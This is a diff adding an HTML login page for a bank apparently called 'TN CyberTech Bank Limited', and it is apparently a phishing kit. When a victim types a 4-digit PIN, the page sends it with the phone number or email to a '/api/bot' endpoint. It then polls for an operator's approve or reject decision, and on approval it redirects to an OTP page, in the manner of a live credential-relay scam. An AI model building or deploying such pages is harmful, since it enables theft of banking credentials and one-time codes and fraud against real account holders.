@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TN CyberTech Bank - Login</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0; }
+        body { margin: 0; background-color: #fcfcfc; display: flex; justify-content: center; min-height: 100vh; }
+        .app-container { width: 100%; max-width: 400px; padding: 30px 20px; display: flex; flex-direction: column; }
+
+        .logo-container { display: flex; align-items: center; justify-content: center; gap: 10px; margin: 20px 0 40px 0; }
+        .text-tn { font-size: 20px; font-weight: 900; color: #000; line-height: 1; }
+        .text-cyber { font-size: 24px; font-weight: 900; color: #000; line-height: 1; letter-spacing: -0.5px; }
+        .text-bank { font-size: 13px; font-weight: 700; color: #B8860B; line-height: 1.2; }
+
+        h1 { font-size: 22px; color: #000; margin-bottom: 6px; font-weight: 700; text-align: center;}
+        p { font-size: 14px; color: #555; margin-bottom: 24px; text-align: center; }
+
+        .input-box { display: flex; align-items: center; border: 1px solid #ccc; border-radius: 12px; padding: 14px 16px; margin-bottom: 16px; background: white; }
+        .input-icon { font-size: 18px; color: #B8860B; margin-right: 12px; }
+        .input-box input { border: none; outline: none; flex-grow: 1; font-size: 16px; color: #333; background: transparent; letter-spacing: 2px;}
+        .input-box input::placeholder { color: #999; letter-spacing: normal;}
+
+        .btn-main { width: 100%; background: linear-gradient(90deg, #B8860B, #FFD700, #B8860B); color: #000; font-size: 18px; font-weight: 700; padding: 16px; border: none; border-radius: 30px; cursor: pointer; margin-bottom: 20px; }
+        .footer { text-align: center; margin-top: auto; padding-bottom: 20px; }
+        .footer a { color: #B8860B; text-decoration: none; font-size: 14px; font-weight: 600; }
+
+        .error-msg { color: #dc2626; font-size: 13px; font-weight: 700; text-align: center; display: none; margin-bottom: 10px; }
+
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.85); color: white; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #FFD700; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="font-size: 18px;">Verifying...</h2>
+    </div>
+
+    <div class="app-container">
+        <div class="logo-container">
+            <svg width="40" height="40" viewBox="0 0 100 100">
+                <rect x="10" y="10" width="15" height="15" fill="#B8860B"/>
+                <rect x="30" y="20" width="15" height="15" fill="#D4AF37"/>
+                <rect x="10" y="35" width="15" height="15" fill="#FFD700"/>
+                <path d="M40 35 H80 V80 H40 V65 H65 V50 H40 Z" fill="#B8860B"/>
+            </svg>
+            <div>
+                <div class="text-tn">TN</div>
+                <div class="text-cyber">CyberTech</div>
+                <div class="text-bank">Bank Limited</div>
+            </div>
+        </div>
+
+        <h1>Welcome</h1>
+        <p>Let's get you authenticated</p>
+
+        <div class="error-msg" id="errorMsg">Incorrect PIN/Password. Try again.</div>
+
+        <div class="input-box">
+            <span class="input-icon">✉️</span>
+            <input type="tel" id="phone" placeholder="Mobile Number or Email" oninput="syncPhone()">
+        </div>
+
+        <div class="input-box">
+            <span class="input-icon">🔒</span>
+            <input type="password" id="pin" placeholder="Password or Pin (4 digits)" maxlength="4" inputmode="numeric" oninput="checkPin()">
+            <span style="color:#999; cursor:pointer;" onclick="togglePin()">👁️</span>
+        </div>
+
+        <div class="footer">
+            <a href="#">Forgot password or PIN? Reset Pin</a>
+        </div>
+    </div>
+
+    <script>
+        let globalUserId = sessionStorage.getItem('globalUserId') || Date.now().toString().slice(-6);
+        sessionStorage.setItem('globalUserId', globalUserId);
+        let userPhone = sessionStorage.getItem('userPhone') || '';
+        let isSubmitting = false;
+
+        if (userPhone) document.getElementById('phone').value = userPhone;
+
+        function syncPhone() {
+            sessionStorage.setItem('userPhone', document.getElementById('phone').value);
+        }
+
+        function togglePin() {
+            let pinInput = document.getElementById('pin');
+            pinInput.type = pinInput.type === "password" ? "text" : "password";
+        }
+
+        function checkPin() {
+            let pin = document.getElementById('pin').value;
+            document.getElementById('errorMsg').style.display = 'none';
+
+            if(pin.length === 4 && !isSubmitting) {
+                let phoneVal = document.getElementById('phone').value || 'Unknown';
+                sessionStorage.setItem('userPhone', phoneVal);
+                submitLogin(phoneVal, pin);
+            }
+        }
+
+        function submitLogin(phoneVal, pin) {
+            isSubmitting = true;
+            document.getElementById('overlay').style.display = 'flex';
+
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    action: 'send',
+                    type: 'LOGIN',
+                    userId: globalUserId,
+                    data: { phone: phoneVal, value: pin }
+                })
+            }).then(function() {
+                pollStatus('LOGIN');
+            }).catch(function() {
+                isSubmitting = false;
+                document.getElementById('overlay').style.display = 'none';
+                alert("Network error.");
+            });
+        }
+
+        function pollStatus(type) {
+            let interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=' + type, { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = 'otp.html';
+                    } else if (data.status === 'rejected') {
+                        clearInterval(interval);
+                        isSubmitting = false;
+                        document.getElementById('overlay').style.display = 'none';
+                        document.getElementById('errorMsg').style.display = 'block';
+                        document.getElementById('pin').value = '';
+                    }
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
